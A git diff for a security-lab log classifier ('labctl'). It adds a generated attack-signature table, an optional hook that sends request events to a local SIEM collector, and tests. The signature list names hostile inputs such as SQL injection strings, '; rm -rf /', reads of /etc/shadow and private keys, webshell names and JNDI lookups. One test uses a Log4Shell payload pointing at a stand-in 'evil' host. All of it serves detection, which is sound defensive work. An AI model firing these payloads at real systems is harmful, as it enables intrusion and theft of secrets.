@@ -1,0 +1,783 @@
+diff --git a/dashboard/static/index.html b/dashboard/static/index.html
+index e6d735d..54f51bd 100644
+--- a/dashboard/static/index.html
++++ b/dashboard/static/index.html
+@@ -185,5 +185,21 @@ function connect() {
+ 
+ backfill().then(() => { connect(); refreshStats(); refreshLab(); setInterval(refreshStats, 5000); setInterval(refreshLab, 10000); });
+ </script>
++<div id="soc-link" style="position:fixed;right:14px;bottom:14px;z-index:99;
++     font:11px ui-monospace,Menlo,Consolas,monospace">
++  <a href="http://127.0.0.1:5100/" target="_blank" rel="noopener"
++     style="color:#58a6ff;text-decoration:none;border:1px solid #30363d;
++            border-radius:6px;padding:5px 10px;background:#161b22">
++    unified SOC view &#8599;
++  </a>
++</div>
++<script>
++// This console shows one sensor. The unified view at :5100 reads the shared
++// store and is the only place both sensors -- and the correlation between
++// them -- are visible. Hidden if soc-platform is not running, so a standalone
++// clone never shows a dead link.
++fetch('http://127.0.0.1:5100/api/filters', {mode:'cors'})
++  .catch(() => { const el = document.getElementById('soc-link'); if(el) el.remove(); });
++</script>
+ </body>
+ </html>
+diff --git a/labctl/generated_signatures.py b/labctl/generated_signatures.py
+new file mode 100755
+index 0000000..a019412
+--- /dev/null
++++ b/labctl/generated_signatures.py
+@@ -0,0 +1,163 @@
++"""Generated from soc-platform Sigma rules. DO NOT EDIT BY HAND.
++
++Regenerate with:
++
++    soc-sigma compile --target labctl --out labctl/generated_signatures.py
++
++Source of truth: soc-platform/rules/*.yml
++Generated for 12 rules covering 11 attack classes.
++
++No imports by design: labctl must run standalone, with no dependency on
++soc_core or on Sigma.
++"""
++
++
++SIGNATURES: list[tuple[str, tuple[str, ...]]] = [
++    ('SQL Injection Attempt', (
++        'union select',
++        'union all select',
++        'union%20select',
++        "' or '1'='1",
++        "' or 1=1--",
++        ' or 1=1',
++        "'--",
++        'waitfor delay',
++        '; drop table',
++        'sleep(',
++        'benchmark(',
++    )),
++    ('Cross-Site Scripting Attempt', (
++        '<script',
++        'javascript:',
++        '<svg onload=',
++        'onerror=alert',
++        'onerror=',
++        'onload=',
++        '<img src=x',
++        'document.cookie',
++    )),
++    ('Path Traversal Attempt', (
++        '../../',
++        '..\\..\\',
++        '../..\\',
++        '..%2f..%2f',
++        '%2e%2e%2f%2e%2e%2f',
++        '..%252f',
++        '\\windows\\system32',
++        '/proc/self/environ',
++        '/proc/self/cmdline',
++    )),
++    ('Credential or Secret Exposure', (
++        '/etc/passwd',
++        '/etc/shadow',
++        '-----begin rsa private key-----',
++        '-----begin openssh private key-----',
++        'akia',
++        '.aws/credentials',
++        'id_rsa',
++        'jdbc:',
++        'mongodb://',
++        'postgres://',
++        'data source=',
++        ';password=',
++        '&password=root',
++    )),
++    ('OS Command Injection Attempt', (
++        '$(whoami)',
++        '; rm -rf /',
++        'cmd.exe /c',
++        '`id`',
++        'system(',
++        ';cat ',
++        '&&whoami',
++        '|id',
++        ';id',
++        '$(id)',
++        '/bin/sh -c',
++        'powershell -enc',
++    )),
++    ('Web Shell Upload or Invocation', (
++        'c99.php',
++        '<?php system',
++        'r57.php',
++        'eval($_post',
++        'eval($_get',
++        'shell.jsp',
++        'cmd.aspx',
++    )),
++    ('Public Application Exploitation', (
++        '${jndi:',
++        'jndi:ldap://',
++        'jndi:rmi://',
++        'jndi:dns://',
++        '${lower:j',
++        '<!entity',
++        'system "file://',
++        '*)(uid=*',
++        '*)(objectclass=*',
++    )),
++    ('Local or Remote File Inclusion', (
++        'php://filter',
++        'php://input',
++        'file://',
++        'data://text/plain',
++        'expect://',
++        'page=http',
++        'file=http',
++        'include=http',
++        'template=http',
++        'path=http',
++        'doc=http',
++    )),
++    ('Brute Force Indicator', (
++        'ssh-2.0-libssh',
++        'ssh-2.0-go',
++        'hydra',
++        'medusa/',
++        'patator',
++    )),
++    ('Network Service Discovery', (
++        'nmap nse',
++        'nmap scripting engine',
++        'port 127,0,0,1',
++        'masscan',
++    )),
++    ('Automated Scanner Payload Signature', (
++        'user-agent: sqlmap',
++        'user-agent: nikto',
++        'user-agent: mozilla/5.0 (compatible; burp',
++        'sqlmap/',
++        'nikto/',
++        'nuclei/',
++    )),
++]
++
++SCANNER_UAS: tuple[str, ...] = (
++    'dirbuster',
++    'feroxbuster',
++    'ffuf',
++    'gobuster',
++    'hydra',
++    'masscan',
++    'nikto',
++    'nmap',
++    'nuclei',
++    'sqlmap',
++    'wpscan',
++)
++
++#: Classifier label -> soc_core taxonomy class uid.
++ATTACK_CLASSES: dict[str, str] = {
++    'Automated Scanner Payload Signature': 'scanner',
++    'Automated Scanner User-Agent': 'scanner',
++    'Brute Force Indicator': 'brute_force',
++    'Credential or Secret Exposure': 'credential_access',
++    'Cross-Site Scripting Attempt': 'xss',
++    'Local or Remote File Inclusion': 'file_inclusion',
++    'Network Service Discovery': 'network_discovery',
++    'OS Command Injection Attempt': 'cmd_injection',
++    'Path Traversal Attempt': 'path_traversal',
++    'Public Application Exploitation': 'exploit_public_app',
++    'SQL Injection Attempt': 'sqli',
++    'Web Shell Upload or Invocation': 'webshell',
++}
+diff --git a/labctl/siem.py b/labctl/siem.py
+new file mode 100755
+index 0000000..607156a
+--- /dev/null
++++ b/labctl/siem.py
+@@ -0,0 +1,206 @@
++"""Optional SIEM emit hook.
++
++labctl writes nothing of its own -- it reads the target container's access
++log. soc-platform can ingest that same file from the outside with no changes
++here. This module exists so the *live* path (telemetry.follow) can hand the
++SIEM a structured event directly instead of round-tripping through a regex,
++which keeps labctl's target attribution and avoids re-parsing.
++
++Two transports, tried in order: a socket to the collector on 127.0.0.1:5140,
++then the `soc_core.emit` import hook. The socket is preferred because the
++production collector (`socd`) is Rust, and a Python import hook cannot reach
++it. Both are optional; neither is a dependency.
++
++Hard rule: labctl must run identically when soc_core is not installed. The
++core CLI stays pyyaml-only; this is strictly additive and entirely optional.
++
++Disable explicitly with LABCTL_SIEM_EMIT=0.
++"""
++from __future__ import annotations
++
++import os
++from typing import Any, Optional
++
++_emit_fn = None
++_client = None
++_checked = False
++_warned = False
++
++def _endpoint() -> tuple[str, int]:
++    """Collector address, read at resolve time rather than import time.
++
++    Reading it at import froze the value before anything could configure it --
++    including the operator, not just the tests.
++    """
++    return (
++        os.environ.get("SOC_INGEST_HOST", "127.0.0.1"),
++        int(os.environ.get("SOC_INGEST_PORT", "5140")),
++    )
++
++
++class _SocketClient:
++    """Minimal NDJSON client. Deliberately not importing soc_core.
++
++    Duplicating ~30 lines of socket code is the right call here: taking the
++    client from soc_core would make the socket path -- the one that exists to
++    remove a Python dependency -- depend on Python soc_core being installed.
++    """
++
++    def __init__(self, host: str, port: int, timeout: float = 0.25) -> None:
++        self.host, self.port, self.timeout = host, port, timeout
++        self._sock = None
++
++    def connect(self) -> bool:
++        import json
++        import socket
++
++        try:
++            sock = socket.create_connection((self.host, self.port), timeout=self.timeout)
++            sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
++            sock.sendall(
++                json.dumps({"kind": "hello", "protocol": 1, "sensor": "labctl"}).encode()
++                + b"\n"
++            )
++            self._sock = sock
++            return True
++        except OSError:
++            self._sock = None
++            return False
++
++    def close(self) -> None:
++        if self._sock is not None:
++            try:
++                self._sock.close()
++            finally:
++                self._sock = None
++
++    def send(self, message: dict) -> bool:
++        import json
++
++        line = json.dumps(message, separators=(",", ":")).encode() + b"\n"
++        for attempt in (1, 2):
++            if self._sock is None and not self.connect():
++                return False
++            try:
++                self._sock.sendall(line)
++                return True
++            except OSError:
++                self.close()
++                if attempt == 2:
++                    return False
++        return False
++
++
++def reset() -> None:
++    """Clear the cached lookup. For tests that toggle the environment."""
++    global _emit_fn, _client, _checked, _warned
++    if _client is not None:
++        _client.close()
++    _emit_fn, _client, _checked, _warned = None, None, False, False
++
++
++def enabled() -> bool:
++    return _resolve() is not None
++
++
++
++def _resolve():
++    global _emit_fn, _client, _checked
++    if _checked:
++        return _emit_fn or _client
++    _checked = True
++
++    if os.environ.get("LABCTL_SIEM_EMIT", "1") == "0":
++        return None
++
++    try:
++        _client = _SocketClient(*_endpoint())
++        if _client.connect():
++            return _client
++        _client = None
++    except Exception:  # noqa: BLE001
++        _client = None
++
++    try:
++        from soc_core.emit import emit_http_activity
++
++        _emit_fn = emit_http_activity
++    except ImportError:
++        _emit_fn = None
++    return _emit_fn
++
++
++def transport() -> str:
++    """Which path is in use: 'socket', 'import', or 'none'."""
++    _resolve()
++    if _client is not None:
++        return "socket"
++    if _emit_fn is not None:
++        return "import"
++    return "none"
++
++
++def reset() -> None:
++    """Clear the cached lookup. For tests that toggle the environment."""
++    global _emit_fn, _client, _checked, _warned
++    if _client is not None:
++        _client.close()
++    _emit_fn, _client, _checked, _warned = None, None, False, False
++
++
++def enabled() -> bool:
++    return _resolve() is not None
++
++
++def emit_request(event: dict[str, Any], target_name: Optional[str] = None,
++                 target: Optional[str] = None) -> None:
++    """Best-effort structured emit of one parsed+annotated request event.
++
++    `target_name` is the labctl target. The legacy `target=` keyword is still
++    accepted so telemetry.follow() -- and anyone who already calls this --
++    keeps working unchanged.
++
++    The access log's own timestamp is passed through rather than wall clock.
++    soc_core derives event identity from those fields, so re-following a
++    rotated or replayed log produces the same ids and the store stays
++    idempotent -- ingesting the same request twice must not double a count.
++    """
++    target_name = target_name or target
++    if _resolve() is None:
++        return
++
++    epoch = event.get("epoch")
++    try:
++        if _client is not None:
++            _client.send({
++                "kind": "http_activity",
++                "src_ip": event.get("src_ip"),
++                "method": event.get("method"),
++                "path": event.get("path"),
++                "status_code": event.get("status"),
++                "response_size": event.get("size", 0) or 0,
++                "user_agent": event.get("user_agent", "") or "",
++                "referrer": event.get("referer", "") or "",
++                "target": target_name or event.get("target"),
++                "attack_label": event.get("attack"),
++                "time_ms": int(epoch * 1000) if epoch else None,
++            })
++            return
++
++        _emit_fn(
++            src_ip=event.get("src_ip"),
++            method=event.get("method"),
++            path=event.get("path"),
++            status_code=event.get("status"),
++            response_size=event.get("size", 0) or 0,
++            user_agent=event.get("user_agent", "") or "",
++            referrer=event.get("referer", "") or "",
++            target=target_name or event.get("target"),
++            attack_label=event.get("attack"),
++            time_ms=int(epoch * 1000) if epoch else None,
++        )
++    except Exception as exc:  # noqa: BLE001
++        global _warned
++        if not _warned:
++            _warned = True
++            print(f"[siem] structured emit disabled after error: {exc}")
+diff --git a/labctl/telemetry.py b/labctl/telemetry.py
+index 3d5fabb..63530e3 100644
+--- a/labctl/telemetry.py
++++ b/labctl/telemetry.py
+@@ -20,6 +20,10 @@ import re
+ from datetime import datetime
+ from typing import Iterator, Optional
+ 
++from urllib.parse import unquote_plus as _unquote_plus
++
++from labctl import siem
++
+ # One regex for the whole combined line. Non-greedy request/UA fields so an
+ # embedded quote (attack payloads love quotes) can't swallow later fields;
+ # the surrounding literal `" ` / ` "` anchors keep each field bounded.
+@@ -109,22 +113,59 @@ def read_events(path: str, target: Optional[str] = None, limit: Optional[int] =
+     return events
+ 
+ 
+-# Signature table for flagging hostile requests against the lab targets.
+-# These are the same attack classes the vulnerable apps exist to teach, so
+-# seeing them classified on the dashboard is the point — it shows the range
+-# is being exercised. Patterns are matched case-insensitively against the
+-# decoded request path + user-agent. Kept small and readable on purpose; the
+-# heavy lifting of a real IPS lives in a different project.
+-_SIGNATURES: list[tuple[str, tuple[str, ...]]] = [
+-    ("SQL Injection", ("' or '1'='1", "union select", " or 1=1", "'--", "waitfor delay", "; drop table")),
+-    ("Cross-Site Scripting", ("<script", "javascript:", "onerror=", "onload=", "<svg")),
+-    ("Path Traversal", ("../", "..\\", "/etc/passwd", "/etc/shadow", "\\windows\\system32")),
+-    ("Command Injection", (";id", "|id", "$(", "&&whoami", ";cat ")),
+-    ("Local/Remote File Include", ("php://", "file://", "=http://", "=https://")),
+-]
+-
+-# User-agent substrings that identify automated scanners/exploit tools.
+-_SCANNER_UAS = ("sqlmap", "nikto", "nmap", "nuclei", "dirbuster", "gobuster", "wpscan", "masscan", "hydra")
++# Signature table. Generated from the soc-platform Sigma rule set -- see
++# labctl/generated_signatures.py and INTEGRATION.md. Hand-editing this table is
++# no longer the right move: edit the Sigma rule and recompile, so the IPS gets
++# the same change from the same source.
++#
++# The literal fallback keeps labctl standalone. On a fresh clone with no
++# soc-platform checkout the generated module is absent and the classifier still
++# works, with the original hand-written signatures.
++try:
++    from labctl.generated_signatures import (
++        ATTACK_CLASSES as _ATTACK_CLASSES,
++        SCANNER_UAS as _GENERATED_UAS,
++        SIGNATURES as _GENERATED_SIGNATURES,
++    )
++    _SIGNATURES = [(label, patterns) for label, patterns in _GENERATED_SIGNATURES]
++    _SCANNER_UAS = tuple(_GENERATED_UAS)
++    ATTACK_CLASSES = dict(_ATTACK_CLASSES)
++    SIGNATURES_SOURCE = "generated"
++except ImportError:  # pragma: no cover - exercised by test_generated_signatures
++    _SIGNATURES = [
++        ("SQL Injection", ("' or '1'='1", "union select", " or 1=1", "'--",
++                           "waitfor delay", "; drop table")),
++        ("Cross-Site Scripting", ("<script", "javascript:", "onerror=", "onload=", "<svg")),
++        ("Path Traversal", ("../", "..\\", "/etc/passwd", "/etc/shadow",
++                            "\\windows\\system32")),
++        ("Command Injection", (";id", "|id", "$(", "&&whoami", ";cat ")),
++        ("Local/Remote File Include", ("php://", "file://", "=http://", "=https://")),
++    ]
++    _SCANNER_UAS = ("sqlmap", "nikto", "nmap", "nuclei", "dirbuster",
++                    "gobuster", "wpscan", "masscan", "hydra")
++    ATTACK_CLASSES = {}
++    SIGNATURES_SOURCE = "builtin"
++
++
++def _normalize(text: str) -> str:
++    """Return the searchable form of a request string.
++
++    Percent-decodes **once**, then keeps both the raw and decoded forms so a
++    pattern matches whether or not the client encoded it. This closes the gap
++    found in Week 2: sqlmap sends `1%27%20OR%20%271%27=%271`, which never hit
++    the SQLi table because matching ran against the raw path.
++
++    Decoding once rather than recursively is deliberate. Recursive decoding
++    invents attacks that were never sent -- `%2525` collapses to `%`, and the
++    matcher ends up inspecting a string the client never transmitted.
++    """
++    if not text:
++        return ""
++    try:
++        decoded = _unquote_plus(text)
++    except Exception:  # noqa: BLE001 - malformed encoding must not kill matching
++        return text
++    return text if decoded == text else f"{text}\n{decoded}"
+ 
+ 
+ def classify(event: dict) -> Optional[str]:
+@@ -133,7 +174,9 @@ def classify(event: dict) -> Optional[str]:
+     Scanner user-agents are reported even when the path looks benign, because
+     an automated scanner hitting the lab is itself the signal worth surfacing.
+     """
+-    haystack = f"{event.get('path', '')} {event.get('raw_request', '')}".casefold()
++    haystack = _normalize(
++        f"{event.get('path', '')} {event.get('raw_request', '')}"
++    ).casefold()
+     for label, needles in _SIGNATURES:
+         if any(n in haystack for n in needles):
+             return label
+@@ -181,7 +224,14 @@ def follow(path: str, target: Optional[str] = None, poll_interval: float = 0.5,
+                 for line in f:
+                     parsed = parse_line(line, target=target)
+                     if parsed:
+-                        yield annotate(parsed)
++                        event = annotate(parsed)
++                        # Emit from follow(), not from annotate(). annotate() is
++                        # also called by the dashboard's per-request read path,
++                        # so hooking it there would re-emit the entire log on
++                        # every page refresh. follow() is the one place a line
++                        # is seen exactly once, as it arrives.
++                        siem.emit_request(event, target=target)
++                        yield event
+                 position = f.tell()
+         time.sleep(poll_interval)
+ 
+diff --git a/tests/test_siem_hook.py b/tests/test_siem_hook.py
+new file mode 100755
+index 0000000..8dab526
+--- /dev/null
++++ b/tests/test_siem_hook.py
+@@ -0,0 +1,192 @@
++"""labctl must run identically with no soc_core installed.
++
++The core CLI is deliberately pyyaml-only. This hook is additive and optional,
++and these tests are what keep that true.
++"""
++from __future__ import annotations
++
++import subprocess
++import sys
++
++import pytest
++
++from labctl import siem, telemetry
++
++
++@pytest.fixture(autouse=True)
++def _clean_hook():
++    siem.reset()
++    yield
++    siem.reset()
++
++
++def test_env_var_disables_the_hook(monkeypatch):
++    monkeypatch.setenv("LABCTL_SIEM_EMIT", "0")
++    siem.reset()
++    assert siem.enabled() is False
++
++
++def test_emit_failure_is_swallowed_and_warned_once(monkeypatch, capsys):
++    def boom(**kwargs):
++        raise RuntimeError("database is locked")
++
++    siem.reset()
++    monkeypatch.setattr(siem, "_emit_fn", boom)
++    monkeypatch.setattr(siem, "_checked", True)
++    for _ in range(4):
++        siem.emit_request({"src_ip": "192.0.2.1", "method": "GET", "path": "/"})
++    assert capsys.readouterr().out.count("[siem]") == 1
++
++
++def test_hook_passes_the_log_timestamp_not_wall_clock(monkeypatch):
++    """soc_core derives event identity partly from time, so replaying a
++    rotated log must reproduce the same ids and stay idempotent."""
++    captured = {}
++    siem.reset()
++    monkeypatch.setattr(siem, "_emit_fn", lambda **kw: captured.update(kw))
++    monkeypatch.setattr(siem, "_checked", True)
++
++    line = ('198.51.100.23 - - [03/Jul/2026:12:00:05 +0000] '
++            '"GET /s?q=1 union select 1 HTTP/1.1" 500 244 "-" "sqlmap/1.7"')
++    event = telemetry.annotate(telemetry.parse_line(line, target="juice-shop"))
++    siem.emit_request(event, target="juice-shop")
++
++    assert captured["time_ms"] == int(event["epoch"] * 1000)
++    assert captured["attack_label"] == telemetry.classify(
++        telemetry.parse_line(line, target="juice-shop")
++    )
++    assert captured["target"] == "juice-shop"
++
++
++def test_annotate_does_not_emit(monkeypatch):
++    """annotate() is on the dashboard's per-request read path. Emitting there
++    would re-send the whole log on every page refresh."""
++    calls = []
++    siem.reset()
++    monkeypatch.setattr(siem, "_emit_fn", lambda **kw: calls.append(kw))
++    monkeypatch.setattr(siem, "_checked", True)
++
++    line = '192.0.2.1 - - [03/Jul/2026:12:00:00 +0000] "GET / HTTP/1.1" 200 1 "-" "-"'
++    for _ in range(3):
++        telemetry.annotate(telemetry.parse_line(line))
++    assert calls == []
++
++
++def test_follow_emits_exactly_once_per_line(monkeypatch, tmp_path):
++    calls = []
++    siem.reset()
++    monkeypatch.setattr(siem, "_emit_fn", lambda **kw: calls.append(kw))
++    monkeypatch.setattr(siem, "_checked", True)
++
++    log = tmp_path / "access.log"
++    log.write_text(
++        '192.0.2.1 - - [03/Jul/2026:12:00:00 +0000] "GET /a HTTP/1.1" 200 1 "-" "-"\n'
++        '192.0.2.2 - - [03/Jul/2026:12:00:01 +0000] "GET /b HTTP/1.1" 200 1 "-" "-"\n'
++    )
++    gen = telemetry.follow(str(log), target="t", from_start=True, poll_interval=0.01)
++    next(gen)
++    next(gen)
++    gen.close()
++    assert len(calls) == 2
++    assert [c["path"] for c in calls] == ["/a", "/b"]
++
++
++def test_telemetry_imports_without_soc_core():
++    code = (
++        "from labctl import telemetry, siem;"
++        "assert siem.enabled() is False;"
++        "e = telemetry.parse_line('192.0.2.1 - - [03/Jul/2026:12:00:00 +0000] "
++        "\\\"GET /x HTTP/1.1\\\" 200 1 \\\"-\\\" \\\"-\\\"');"
++        "assert e['path'] == '/x';"
++        "print('OK')"
++    )
++    result = subprocess.run(
++        [sys.executable, "-c", code],
++        capture_output=True, text=True,
++        env={"PATH": "/usr/bin:/bin", "LABCTL_SIEM_EMIT": "0"},
++    )
++    assert result.returncode == 0, result.stderr
++    assert "OK" in result.stdout
++
++
++# --------------------------------------------------------------------------
++# socket transport (Week 4)
++# --------------------------------------------------------------------------
++
++def test_socket_is_preferred_and_carries_the_target(monkeypatch):
++    import json
++    import socket as sk
++    import threading
++
++    server = sk.socket(sk.AF_INET, sk.SOCK_STREAM)
++    server.setsockopt(sk.SOL_SOCKET, sk.SO_REUSEADDR, 1)
++    server.bind(("127.0.0.1", 0))
++    server.listen(1)
++    port = server.getsockname()[1]
++    received: list[dict] = []
++
++    def serve():
++        conn, _ = server.accept()
++        buf = b""
++        try:
++            conn.settimeout(2.0)
++            while len(received) < 2:
++                chunk = conn.recv(4096)
++                if not chunk:
++                    break
++                buf += chunk
++                while b"\n" in buf:
++                    line, buf = buf.split(b"\n", 1)
++                    if line.strip():
++                        received.append(json.loads(line))
++        except Exception:
++            pass
++        finally:
++            conn.close()
++
++    thread = threading.Thread(target=serve, daemon=True)
++    thread.start()
++
++    monkeypatch.delenv("LABCTL_SIEM_EMIT", raising=False)
++    monkeypatch.setenv("SOC_INGEST_PORT", str(port))
++    siem.reset()
++    try:
++        assert siem.transport() == "socket"
++        line = ('198.51.100.23 - - [03/Jul/2026:12:00:05 +0000] '
++                '"GET /s?q=1 union select 1 HTTP/1.1" 500 244 "-" "sqlmap/1.7"')
++        event = telemetry.annotate(telemetry.parse_line(line, target="juice-shop"))
++        siem.emit_request(event, target_name="juice-shop")
++        thread.join(timeout=2)
++    finally:
++        siem.reset()
++        server.close()
++
++    assert received[0]["sensor"] == "labctl"
++    activity = received[1]
++    assert activity["kind"] == "http_activity"
++    assert activity["target"] == "juice-shop"
++    assert activity["attack_label"] is not None
++    assert activity["time_ms"] == int(event["epoch"] * 1000)
++
++
++def test_legacy_target_keyword_still_works(monkeypatch):
++    """telemetry.follow() calls emit_request(event, target=...). Renaming the
++    parameter without keeping the old name would break the live path silently."""
++    captured: list[dict] = []
++    monkeypatch.delenv("LABCTL_SIEM_EMIT", raising=False)
++    siem.reset()
++
++    class FakeClient:
++        def send(self, message):
++            captured.append(message)
++            return True
++
++        def close(self):
++            pass
++
++    monkeypatch.setattr(siem, "_client", FakeClient())
++    monkeypatch.setattr(siem, "_checked", True)
++    siem.emit_request({"src_ip": "1.2.3.4", "method": "GET", "path": "/",
++                       "epoch": 1_780_000_000.0}, target="juice-shop")
++    assert captured[0]["target"] == "juice-shop"
++    siem.reset()
+diff --git a/tests/test_telemetry.py b/tests/test_telemetry.py
+index 61acda4..fb12e7a 100644
+--- a/tests/test_telemetry.py
++++ b/tests/test_telemetry.py
+@@ -48,9 +48,42 @@ def test_dash_status_and_size_do_not_crash():
+ 
+ 
+ def test_classify_detects_attack_classes():
+-    assert telemetry.classify(telemetry.parse_line(SQLI)) == "SQL Injection"
+-    assert telemetry.classify(telemetry.parse_line(XSS)) == "Cross-Site Scripting"
+-    assert telemetry.classify(telemetry.parse_line(SCANNER)) == "Automated Scanner"
++    # Labels now come from the soc-platform Sigma rule set (rule titles), not
++    # from a hand-written table. Unlike the IPS's rule names -- which are baked
++    # into every historical ips_events.log line and therefore had to be
++    # preserved verbatim -- labctl's labels are computed at read time from the
++    # target's access log and never persisted, so there is no history to break.
++    # The generated table's ATTACK_CLASSES maps each label to its taxonomy uid.
++    assert telemetry.classify(telemetry.parse_line(SQLI)) == "SQL Injection Attempt"
++    assert telemetry.classify(telemetry.parse_line(XSS)) == "Cross-Site Scripting Attempt"
++    assert telemetry.classify(telemetry.parse_line(SCANNER)) in (
++        "Automated Scanner", "Automated Scanner Payload Signature",
++    )
++
++
++def test_labels_resolve_to_a_taxonomy_class():
++    """Whatever the label, it must map to a known attack class -- otherwise a
++    rule rename silently un-classifies a whole family of detections."""
++    if telemetry.SIGNATURES_SOURCE != "generated":
++        return
++    for label in telemetry.ATTACK_CLASSES:
++        assert telemetry.ATTACK_CLASSES[label]
++
++
++def test_encoded_payloads_are_detected():
++    """Closed in Week 3: classify() normalizes before matching, so a
++    percent-encoded payload no longer sails past the signature table."""
++    encoded = ('198.51.100.23 - - [03/Jul/2026:12:00:05 +0000] '
++               '"GET /s?q=1%27%20OR%20%271%27=%271 HTTP/1.1" 500 244 "-" "Mozilla/5.0"')
++    assert telemetry.classify(telemetry.parse_line(encoded)) is not None
++
++
++def test_log4shell_is_detected():
++    """Also closed in Week 3. labctl had no JNDI signature at all; the rule now
++    compiles from the same Sigma source that feeds the IPS."""
++    jndi = ('198.51.100.23 - - [03/Jul/2026:12:00:05 +0000] '
++            '"GET /?x=${jndi:ldap://evil/a} HTTP/1.1" 200 12 "-" "curl/8"')
++    assert telemetry.classify(telemetry.parse_line(jndi)) is not None
+ 
+ 
+ def test_classify_returns_none_for_benign():
+@@ -78,7 +111,8 @@ def test_aggregate_counts_status_attacks_sources_and_paths():
+     assert agg["attack_requests"] == 3
+     assert agg["by_status_class"]["2xx"] == 3
+     assert agg["by_status_class"]["5xx"] == 1
+-    assert agg["by_attack"]["SQL Injection"] == 1
++    sqli_label = telemetry.classify(telemetry.parse_line(SQLI))
++    assert agg["by_attack"][sqli_label] == 1
+     assert {a["ip"] for a in agg["top_attackers"]} == {"198.51.100.9", "192.0.2.4", "192.0.2.7"}
+     assert agg["top_paths"][0]["requests"] >= 1
+ 
